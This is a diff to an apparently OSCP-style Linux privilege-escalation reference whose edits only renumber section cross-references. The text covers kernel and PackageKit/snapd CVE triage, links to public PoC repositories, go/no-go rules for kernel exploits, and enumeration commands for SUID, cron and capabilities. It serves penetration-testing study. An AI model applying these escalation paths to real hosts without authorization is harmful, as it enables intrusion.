-<p><strong>Do not list <code>LD_PRELOAD</code>/<code>LD_LIBRARY_PATH</code> as a hijack vector for a SUID target:</strong> the loader ignores them for setuid binaries. They matter only for a non-setuid privileged process or where sudo preserves them via <code>env_keep</code> (see 12.13).</p>
+<p><strong>Do not list <code>LD_PRELOAD</code>/<code>LD_LIBRARY_PATH</code> as a hijack vector for a SUID target:</strong> the loader ignores them for setuid binaries. They matter only for a non-setuid privileged process or where sudo preserves them via <code>env_keep</code> (see 9.13).</p>
 <p>ELF:</p>
 <pre class="ref-code"><code class="language-bash">readelf -d /path/to/binary | grep -E 'RPATH|RUNPATH|NEEDED'
 ldd /path/to/binary
 </code></pre>
 </details>
 <details id="ref-12-28-kernel-driver-package-cve-triage">
-<summary>12.28 Kernel / Driver / Package CVE Triage</summary>
+<summary>9.28 Kernel / Driver / Package CVE Triage</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this only after configuration privesc is exhausted and exact versions are known.</p><p><b>Expected output:</b> Look for a CVE whose affected range, preconditions, and PoC all match this host.</p><p><b>If it fails:</b> If it fails triage, park kernel exploits and re-enumerate; wrong-kernel exploits crash boxes.</p></div>
 <blockquote>
 <p>✅ <strong>MANUAL EXPLOITATION MAY BE EXAM-COMPATIBLE</strong> · ! LAST RESORT · <code>[REQ:LOCAL_SHELL] [REQ:EXACT_BUILD] [REQ:CONFIG] [REQ:SAFE_RECOVERY]</code></p>
@@ -913,7 +913,7 @@ Local exploitability
 <table>
 <thead><tr><th>CVE</th><th>Component</th><th>Why it belongs in the checklist</th><th>Affected / fixed</th><th>Gate command</th></tr></thead>
 <tbody>
-<tr><td>CVE-2026-41651</td><td>PackageKit</td><td>Local root via PackageKit TOCTOU</td><td>Affected 1.0.2–1.3.4, fixed 1.3.5</td><td>See 12.23 (canonical card)</td></tr>
+<tr><td>CVE-2026-41651</td><td>PackageKit</td><td>Local root via PackageKit TOCTOU</td><td>Affected 1.0.2–1.3.4, fixed 1.3.5</td><td>See 9.23 (canonical card)</td></tr>
 <tr><td>CVE-2026-3888</td><td>snapd</td><td>Ubuntu local privilege escalation (snap-confine + tmpfiles race)</td><td>CVSS 7.8 · 17 Mar 2026 · fixed snapd 2.75 / 2.73+ubuntu24.04.2</td><td><code>snap version</code>; <code>ls -ld /tmp/.snap</code></td></tr>
 <tr><td>CVE-2026-8933</td><td>snap-confine</td><td>Set-capabilities LPE (CWE-250)</td><td>CVSS 7.8 · 21 Jul 2026 · fixed snapd 2.76.1 / 2.76+ubuntu24.04.1 · set-capabilities installs only</td><td><code>getcap $(command -v snap-confine)</code> — empty = setuid-root, not affected</td></tr>
 <tr><td>CVE-2026-15226</td><td>snapd/snap-confine</td><td>Seccomp setuid bypass — confined root escapes to unconfined root</td><td>CVSS 8.4 · 21 Jul 2026 · fixed snapd 2.76.1 / 2.76+ubuntu24.04.1</td><td><code>snap version</code> first</td></tr>
@@ -923,10 +923,10 @@ Local exploitability
 <tr><td>CVE-2026-43433</td><td>Linux kernel Binder</td><td>NOT a standalone LPE — requires another Binder bug/primitive; reference only</td><td><b>UNVERIFIED</b> — no affected/fixed version in this file; check NVD</td><td>See the note below the table — do not pursue alone</td></tr>
 </tbody></table>
 <p><b>Dirty COW — CVE-2016-5195 (kernel &lt;4.8.3):</b> disclosed 19 Oct 2016 · CVSS 7.8 · fixed 4.8.3. Race on copy-on-write — overwrites read-only mappings (e.g. /etc/passwd, SUID binaries). Gate: <code>uname -r</code>.</p>
-<p><b>DirtyPipe — CVE-2022-0847 (kernel 5.8–5.16.11 / 5.15.25 / 5.10.102):</b> disclosed 7 Mar 2022 · CVSS 7.8 · fixed 5.16.11, 5.15.25, 5.10.102. Pipe-buffer flag bug — overwrites read-only file contents (SUID binary or /etc/passwd). Gate: <code>uname -r</code>. Full PoC steps in 03 §7.2.</p>
+<p><b>DirtyPipe — CVE-2022-0847 (kernel 5.8–5.16.11 / 5.15.25 / 5.10.102):</b> disclosed 7 Mar 2022 · CVSS 7.8 · fixed 5.16.11, 5.15.25, 5.10.102. Pipe-buffer flag bug — overwrites read-only file contents (SUID binary or /etc/passwd). Gate: <code>uname -r</code>. Full PoC steps in §12.2.</p>
 <p><b>CVE-2026-43433 — Linux kernel Binder — NOT a standalone LPE; requires another Binder bug/primitive. Reference only; do not pursue alone.</b> (In the LPE table above as a non-LPE reference — it is not a standalone local privilege escalation.)</p>
 <h3>Appendix — unverified research: do not start here</h3>
-<p>The following have <b>no CVE, no affected/fixed version and no date</b> in this file and are kept only as requested, not as exam starting points: GhostLock (12.3 — SMB availability, not LPE), DirtyFrag (12.4), Bad-epoll (12.6), Fragnesia (12.7). Verify each against its linked repo / NVD before any use, and only after every verified path above is exhausted.</p>
+<p>The following have <b>no CVE, no affected/fixed version and no date</b> in this file and are kept only as requested, not as exam starting points: GhostLock (9.3 — SMB availability, not LPE), DirtyFrag (9.4), Bad-epoll (9.6), Fragnesia (9.7). Verify each against its linked repo / NVD before any use, and only after every verified path above is exhausted.</p>
 <p>References:</p>
 <ul>
 <li><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-41651" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-41651 ↗</a></li>
@@ -940,7 +940,7 @@ Local exploitability
 </ul>
 </details>
 <details id="ref-12-29-kernel-exploit-decision-rule">
-<summary>12.29 Kernel Exploit Decision Rule</summary>
+<summary>9.29 Kernel Exploit Decision Rule</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this before running any kernel exploit, as the go/no-go gate.</p><p><b>Expected output:</b> Look for four yes answers: version, preconditions, understandable PoC, revert plan.</p><p><b>If it fails:</b> If it fails the gate, do not run it; a crashed exam box costs more than a parked lead.</p></div>
 <p>Before compiling/running a kernel exploit:</p>
 <ul>
@@ -966,23 +966,23 @@ command -v tmux &amp;&amp; tmux new -s exam2 || echo "no tmux — open a second 
 <p><strong>OSCP rule:</strong> a reliable service/configuration privilege escalation is
 normally preferable to a fragile kernel exploit.</p>
 </details>
-<p><strong>Moved here from before 12.11:</strong> the cards below (12.3–12.9) are unverified kernel research. They sit after the kernel decision rule on purpose — do not start here.</p>
+<p><strong>Moved here from before 9.11:</strong> the cards below (9.3–9.9) are unverified kernel research. They sit after the kernel decision rule on purpose — do not start here.</p>
 <details id="ref-12-3-ghostlock-smb-availability-research">
-<summary>12.3 GhostLock — SMB Availability Research</summary>
+<summary>9.3 GhostLock — SMB Availability Research</summary>
 <p>Reference: <a data-pre-exam-only href="https://github.com/kimd155/ghostlock" target="_blank" rel="noopener noreferrer">https://github.com/kimd155/ghostlock ↗</a></p>
 <p><strong>Classification note:</strong> GhostLock is not a Linux LPE CVE; it is SMB
 availability research. Preserved here as requested.</p>
-<p><b>UNVERIFIED RESEARCH — do not start here.</b> No CVE, no affected/fixed version, no date in this file. See the appendix note at the end of the Linux sections (12.28) for the full unverified-research list.</p>
+<p><b>UNVERIFIED RESEARCH — do not start here.</b> No CVE, no affected/fixed version, no date in this file. See the appendix note at the end of the Linux sections (9.28) for the full unverified-research list.</p>
 </details>
 <details id="ref-12-4-dirtyfrag">
-<summary>12.4 DirtyFrag</summary>
+<summary>9.4 DirtyFrag</summary>
 <p>Reference: <a data-pre-exam-only href="https://github.com/V4bel/dirtyfrag" target="_blank" rel="noopener noreferrer">https://github.com/V4bel/dirtyfrag ↗</a></p>
 <p>Preserved as a Linux kernel privilege-escalation research reference.
 Validate affected kernels and prerequisites.</p>
-<p><b>UNVERIFIED RESEARCH — do not start here.</b> No CVE, no affected/fixed version, no date in this file. See the appendix note at the end of the Linux sections (12.28).</p>
+<p><b>UNVERIFIED RESEARCH — do not start here.</b> No CVE, no affected/fixed version, no date in this file. See the appendix note at the end of the Linux sections (9.28).</p>
 </details>
 <details id="ref-12-5-dirtyclone-cve-2026-43503">
-<summary>12.5 DirtyClone — CVE-2026-43503</summary>
+<summary>9.5 DirtyClone — CVE-2026-43503</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this only when kernel evidence matches DirtyClone and you already have a local shell.</p></div>
 <p>Reference: <a data-pre-exam-only href="https://github.com/entra1337/DirtyClone" target="_blank" rel="noopener noreferrer">https://github.com/entra1337/DirtyClone ↗</a></p>
 <p>Python PoC for Linux kernel LPE via page-cache corruption. Verify exact
@@ -997,21 +997,21 @@ unshare -Urn id
 # prerequisite. It does not prove the DirtyClone exploit works here.</code></pre>
 </details>
 <details id="ref-12-6-bad-epoll">
-<summary>12.6 Bad-epoll</summary>
+<summary>9.6 Bad-epoll</summary>
 <p>Reference: <a data-pre-exam-only href="https://github.com/J-jaeyoung/bad-epoll" target="_blank" rel="noopener noreferrer">https://github.com/J-jaeyoung/bad-epoll ↗</a></p>
 <p>Preserved as a kernel exploitation research reference. Confirm affected
 versions and prerequisites.</p>
-<p><b>UNVERIFIED RESEARCH — do not start here.</b> No CVE, no affected/fixed version, no date in this file. See the appendix note at the end of the Linux sections (12.28).</p>
+<p><b>UNVERIFIED RESEARCH — do not start here.</b> No CVE, no affected/fixed version, no date in this file. See the appendix note at the end of the Linux sections (9.28).</p>
 </details>
 <details id="ref-12-7-fragnesia">
-<summary>12.7 Fragnesia</summary>
+<summary>9.7 Fragnesia</summary>
 <p>Reference:
 <a data-pre-exam-only href="https://github.com/v12-security/pocs/blob/main/fragnesia%2FREADME.md" target="_blank" rel="noopener noreferrer">https://github.com/v12-security/pocs/blob/main/fragnesia%2FREADME.md ↗</a></p>
 <p>Validate affected kernel versions, configuration and prerequisites.</p>
-<p><b>UNVERIFIED RESEARCH — do not start here.</b> No CVE, no affected/fixed version, no date in this file. See the appendix note at the end of the Linux sections (12.28).</p>
+<p><b>UNVERIFIED RESEARCH — do not start here.</b> No CVE, no affected/fixed version, no date in this file. See the appendix note at the end of the Linux sections (9.28).</p>
 </details>
 <details id="ref-12-8-ovswrap-cve-2026-64531">
-<summary>12.8 OVSwrap — CVE-2026-64531</summary>
+<summary>9.8 OVSwrap — CVE-2026-64531</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this only when the host matches OVSwrap prerequisites exactly.</p><p><b>Needs:</b> local shell and version evidence for the affected component.</p><p><b>Expected output:</b> Look for root id output after the PoC, not just a clean exit code.</p></div>
 <p>Reference: <a data-pre-exam-only href="https://github.com/HackSpeak/CVE-2026-64531" target="_blank" rel="noopener noreferrer">https://github.com/HackSpeak/CVE-2026-64531 ↗</a></p>
 <p>Linux kernel Open vSwitch LPE research PoC. Verify the required Open
@@ -1024,11 +1024,11 @@ ls /sys/module/openvswitch 2&gt;/dev/null
 # If either fallback shows OVS, the lsmod-negative result was wrong — continue the gate.</code></pre>
 </details>
 <details id="ref-12-9-pack2theroot-cve-2026-41651">
-<summary>12.9 Pack2TheRoot — CVE-2026-41651</summary>
+<summary>9.9 Pack2TheRoot — CVE-2026-41651</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this only when package tooling versions match Pack2TheRoot prerequisites.</p><p><b>Needs:</b> local shell and exact package manager version evidence.</p><p><b>Expected output:</b> Look for root execution proven by id, with the package state recorded.</p><p><b>If it fails:</b> If it fails, versions are patched; return to configuration vectors.</p></div>
 <p>Reference: <a data-pre-exam-only href="https://github.com/shibaaa204/Pack2TheRoot.git" target="_blank" rel="noopener noreferrer">https://github.com/shibaaa204/Pack2TheRoot.git ↗</a></p>
 <p>PackageKit LPE PoC. Verify the exact PackageKit version/configuration.</p>
-<p><b>UNVERIFIED / triage only — verify before use.</b> Same CVE as 12.23 — 12.23 is the canonical card; this card is a pointer only, not a second CVE. Gate: <code>pkcon --version</code> (affected PackageKit 1.0.2–1.3.4, fixed in 1.3.5); if 1.3.5 or higher, park it. See 12.23 for the NVD summary and 12.29 for the crash/recovery plan.</p>
+<p><b>UNVERIFIED / triage only — verify before use.</b> Same CVE as 9.23 — 9.23 is the canonical card; this card is a pointer only, not a second CVE. Gate: <code>pkcon --version</code> (affected PackageKit 1.0.2–1.3.4, fixed in 1.3.5); if 1.3.5 or higher, park it. See 9.23 for the NVD summary and 9.29 for the crash/recovery plan.</p>
 <pre class="ref-code"><code class="language-bash">pkcon --version | head -n 1
 # If the version is 1.3.5 or higher, park it — the CVE is fixed.
 # Second shell BEFORE any PoC attempt (the daemon can crash and strand you):
@@ -1037,10 +1037,10 @@ command -v tmux &amp;&amp; tmux new -s second || echo "no tmux — open a second
 # PackageKit version, and only then run the PoC from the first shell.</code></pre>
 </details>
 <details id="ref-12-30-linux-privesc-decision-tree-60-second-pass">
-<summary>12.30 Linux PrivEsc Decision Tree — 60-Second Triage Pass (Baseline Only)</summary>
+<summary>9.30 Linux PrivEsc Decision Tree — 60-Second Triage Pass (Baseline Only)</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this for a 60-second triage pass on any Linux foothold before deep dives.</p><p><b>Needs:</b> id, sudo -l, SUID/capability/cron quick outputs.</p><p><b>If it fails:</b> If it fails to rank a vector, run automated enumeration and validate manually.</p></div>
 <p><code>[LINUX:TREE]</code></p>
-<p><b>Canonical order = the unified 12-step desk order</b> (baseline → filesystem → automated → credentials → sudo → SUID/caps → scheduled → processes → writable → platform → re-enumerate → kernel). This 60-second pass follows that same order — time-box it: stop after ~60 s and park the rest; 12.31's trees are indexed by finding, not by sequence.</p>
+<p><b>Canonical order = the unified 12-step desk order</b> (baseline → filesystem → automated → credentials → sudo → SUID/caps → scheduled → processes → writable → platform → re-enumerate → kernel). This 60-second pass follows that same order — time-box it: stop after ~60 s and park the rest; 9.31's trees are indexed by finding, not by sequence.</p>
 <pre class="ref-code"><code class="language-text">LOW PRIV USER
     ↓
 Baseline (whoami / id / uname / listeners)
@@ -1050,7 +1050,7 @@ Filesystem / software triage
 Credentials / SSH / history / configs
     ↓
 Automated pass — SAVE + READ (linpeas/lse/pspy) — NOT part of the 60 s:
-linpeas alone runs for minutes and pspy is meant to run 60–120 s (see 12.12).
+linpeas alone runs for minutes and pspy is meant to run 60–120 s (see 9.12).
 Start it in parallel, keep doing the manual pass, and read its output after.
     ↓
 sudo -l
@@ -1077,7 +1077,7 @@ Kernel/package CVE
 </code></pre>
 </details>
 <details id="ref-12-31-linux-practical-attack-trees-finding-validation-path">
-<summary>12.31 Linux Practical Attack Trees — Finding → Validation → Path</summary>
+<summary>9.31 Linux Practical Attack Trees — Finding → Validation → Path</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when you have a finding and need the validation steps to a root path.</p><p><b>If it fails:</b> If it fails validation, the finding is not exploitable here; record why and rotate.</p></div>
 <p><code>[LINUX:TREE]</code></p>
 <p>Use these <strong>after the 60-second pass</strong>. The objective is to turn a promising enumeration result into a short, testable hypothesis instead of rereading the entire Linux section. The trees are indexed by finding; the canonical sequence is the unified 12-step desk order in 12.30.</p>
@@ -1118,7 +1118,7 @@ Does effective UID/GID survive the relevant operation?
   ├─ YES → validate minimal privileged capability
   └─ NO  → inspect wrapper/helper/dependencies instead
 </code></pre>
-<pre class="ref-code"><code class="language-bash">find / -perm /6000 -type f -ls 2&gt;/dev/null | tee /tmp/suid-sgid.txt  # one scan — derive SUID/SGID from it (12.14)
+<pre class="ref-code"><code class="language-bash">find / -perm /6000 -type f -ls 2&gt;/dev/null | tee /tmp/suid-sgid.txt  # one scan — derive SUID/SGID from it (9.14)
 ls -l /path/to/binary
 file /path/to/binary
 </code></pre>
@@ -1190,8 +1190,8 @@ Can I observe the trigger with pspy?
 <pre class="ref-code"><code class="language-bash">cat /etc/crontab
 ls -la /etc/cron.d /etc/cron.* 2&gt;/dev/null
 crontab -l 2&gt;/dev/null
-ls -l /tmp/pspy* 2&gt;/dev/null || echo "pspy not downloaded — do 12.12 first (sha256sum -c SHA256SUMS)"
-/tmp/pspy -pf -i 1000  # 12.12 downloaded it as /tmp/pspy, not ./pspy64
+ls -l /tmp/pspy* 2&gt;/dev/null || echo "pspy not downloaded — do 9.12 first (sha256sum -c SHA256SUMS)"
+/tmp/pspy -pf -i 1000  # 9.12 downloaded it as /tmp/pspy, not ./pspy64
 </code></pre>
 <h4>Tree F — systemd service/timer looks writable</h4>
 <pre class="ref-code"><code class="language-text">SYSTEMD FINDING
@@ -1240,7 +1240,7 @@ Can privileged program be triggered reliably?
 <pre class="ref-code"><code class="language-bash"># Filter to plausible executable names (lowercase tool names, no spaces/punct),
 # then resolve each against $PATH — the old regex matched nearly any word:
 strings /path/to/privileged-binary | grep -E '^[a-z][a-z0-9_.-]{1,30}$' | sort -u
-command -v &lt;candidate&gt;   # repeat per candidate — YOUR shell's PATH only; resolve against the privileged process's PATH (see 12.17)
+command -v &lt;candidate&gt;   # repeat per candidate — YOUR shell's PATH only; resolve against the privileged process's PATH (see 9.17)
 # NOTE: strace on a setuid binary is refused / drops privileges for a
 # low-priv user — trace only a non-setuid wrapper where permitted.
 printf '%s\n' "$PATH" | tr ':' '\n'
